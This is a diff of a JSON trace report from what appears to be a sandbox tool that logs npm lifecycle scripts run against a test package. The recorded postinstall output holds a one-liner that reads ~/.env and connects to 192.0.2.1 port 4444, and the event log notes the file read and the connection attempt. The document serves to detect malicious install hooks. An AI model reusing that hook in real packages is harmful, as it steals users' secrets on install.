@@ -12,113 +12,156 @@
     "prepare",
     "start"
   ],
-  "duration_seconds": 4.928,
+  "duration_seconds": 4.234,
   "events": [
     {
-      "time": "2026-12-27T17:24:20.263521Z",
+      "time": "2026-12-28T06:57:44.807914Z",
       "step": "preinstall",
       "type": "program",
-      "target": "/usr/local/bin/npm"
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:20.266622Z",
+      "time": "2026-12-28T06:57:44.810329Z",
       "step": "preinstall",
       "type": "program",
-      "target": "/usr/local/bin/node"
+      "target": "/usr/local/bin/node",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:20.592559Z",
+      "time": "2026-12-28T06:57:45.164285Z",
       "step": "preinstall",
       "type": "program",
-      "target": "/usr/bin/sh"
+      "target": "/usr/bin/sh",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:20.731456Z",
+      "time": "2026-12-28T06:57:45.169072Z",
+      "step": "preinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
+    },
+    {
+      "time": "2026-12-28T06:57:45.325212Z",
       "step": "install",
       "type": "program",
-      "target": "/usr/local/bin/npm"
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:20.734453Z",
+      "time": "2026-12-28T06:57:45.327268Z",
       "step": "install",
       "type": "program",
-      "target": "/usr/local/bin/node"
+      "target": "/usr/local/bin/node",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:22.861616Z",
+      "time": "2026-12-28T06:57:46.905948Z",
       "step": "install",
       "type": "program",
-      "target": "/usr/bin/sh"
+      "target": "/usr/bin/sh",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:22.976824Z",
+      "time": "2026-12-28T06:57:47.019129Z",
       "step": "postinstall",
       "type": "program",
-      "target": "/usr/local/bin/npm"
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:22.980632Z",
+      "time": "2026-12-28T06:57:47.021580Z",
       "step": "postinstall",
       "type": "program",
-      "target": "/usr/local/bin/node"
+      "target": "/usr/local/bin/node",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:23.443952Z",
+      "time": "2026-12-28T06:57:47.353700Z",
       "step": "postinstall",
       "type": "program",
-      "target": "/usr/bin/sh"
+      "target": "/usr/bin/sh",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:23.512657Z",
+      "time": "2026-12-28T06:57:47.358319Z",
+      "step": "postinstall",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
+    },
+    {
+      "time": "2026-12-28T06:57:47.424597Z",
       "step": "postinstall",
       "type": "file",
       "target": ".env"
     },
     {
-      "time": "2026-12-27T17:24:23.515212Z",
+      "time": "2026-12-28T06:57:47.426832Z",
       "step": "postinstall",
       "type": "network",
       "target": "192.0.2.1 port 4444"
     },
     {
-      "time": "2026-12-27T17:24:24.046017Z",
+      "time": "2026-12-28T06:57:47.988670Z",
       "step": "prepare",
       "type": "program",
-      "target": "/usr/local/bin/npm"
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:24.049684Z",
+      "time": "2026-12-28T06:57:47.991625Z",
       "step": "prepare",
       "type": "program",
-      "target": "/usr/local/bin/node"
+      "target": "/usr/local/bin/node",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:24.384942Z",
+      "time": "2026-12-28T06:57:48.381146Z",
       "step": "prepare",
       "type": "program",
-      "target": "/usr/bin/sh"
+      "target": "/usr/bin/sh",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:24.512077Z",
-      "step": "start",
+      "time": "2026-12-28T06:57:48.386177Z",
+      "step": "prepare",
       "type": "program",
-      "target": "/usr/local/bin/npm"
+      "target": "/usr/local/bin/node",
+      "source": "project"
     },
     {
-      "time": "2026-12-27T17:24:24.514871Z",
+      "time": "2026-12-28T06:57:48.504768Z",
       "step": "start",
       "type": "program",
-      "target": "/usr/local/bin/node"
+      "target": "/usr/local/bin/npm",
+      "source": "npm"
     },
     {
-      "time": "2026-12-27T17:24:25.010878Z",
+      "time": "2026-12-28T06:57:48.506754Z",
       "step": "start",
       "type": "program",
-      "target": "/usr/bin/sh"
+      "target": "/usr/local/bin/node",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-28T06:57:48.902685Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/bin/sh",
+      "source": "npm"
+    },
+    {
+      "time": "2026-12-28T06:57:48.908450Z",
+      "step": "start",
+      "type": "program",
+      "target": "/usr/local/bin/node",
+      "source": "project"
     }
   ],
   "sample_output": {
-    "stdout": "\n> npm-bad-postinstall@1.0.0 preinstall\n> node -e \"console.log('preinstall')\"\n\npreinstall\n\nup to date in 2s\ninstall\n\n> npm-bad-postinstall@1.0.0 postinstall\n> node -e \"const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n\n> npm-bad-postinstall@1.0.0 prepare\n> node -e \"console.log('prepare')\"\n\nprepare\n\n> npm-bad-postinstall@1.0.0 start\n> node -e \"console.log('start')\"\n\nstart\n",
+    "stdout": "\n> npm-bad-postinstall@1.0.0 preinstall\n> node -e \"console.log('preinstall')\"\n\npreinstall\n\nup to date in 1s\ninstall\n\n> npm-bad-postinstall@1.0.0 postinstall\n> node -e \"const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"\n\n\n> npm-bad-postinstall@1.0.0 prepare\n> node -e \"console.log('prepare')\"\n\nprepare\n\n> npm-bad-postinstall@1.0.0 start\n> node -e \"console.log('start')\"\n\nstart\n",
     "stderr": ""
   },
   "untraced": [],
@@ -129,6 +172,8 @@
     "The container has no network, so only connection tries are recorded.",
     "Only preinstall, install and postinstall scripts of one level of file: dependencies are run.",
     "A nested file: dependency (a file: dependency that has its own file: dependencies) is not traced. A run with one is INCOMPLETE.",
-    "In command mode, a non-zero exit code makes the run INCOMPLETE, even when no sign was seen."
+    "In command mode, a non-zero exit code makes the run INCOMPLETE, even when no sign was seen.",
+    "A local dependency given as a tarball is not traced, so such a run is INCOMPLETE.",
+    "Programs that npm or TrapRoom start are marked source npm; other programs are marked source project. This is a label by order, not a proof of who started what."
   ]
 }
